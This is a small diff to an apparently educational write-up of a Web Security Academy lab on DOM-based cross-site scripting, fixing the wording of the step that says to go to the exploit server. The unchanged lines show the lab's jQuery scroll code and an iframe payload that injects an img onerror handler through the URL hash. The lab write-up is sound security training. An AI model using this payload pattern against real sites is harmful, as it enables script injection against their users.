@@ -225,7 +225,7 @@ viewed.***
             if (post) post.get(0).scrollIntoView();
         });
         ```
-    2. *Go to exploit server and in the body write the exploit.
+    2. *Go to exploit server* and in the body, write the exploit.
         ```html
         <iframe src="https://uuid.web-security-academy.net/#" onload="this.src+='<img src=1 onerror=print(1)>'">
         ```
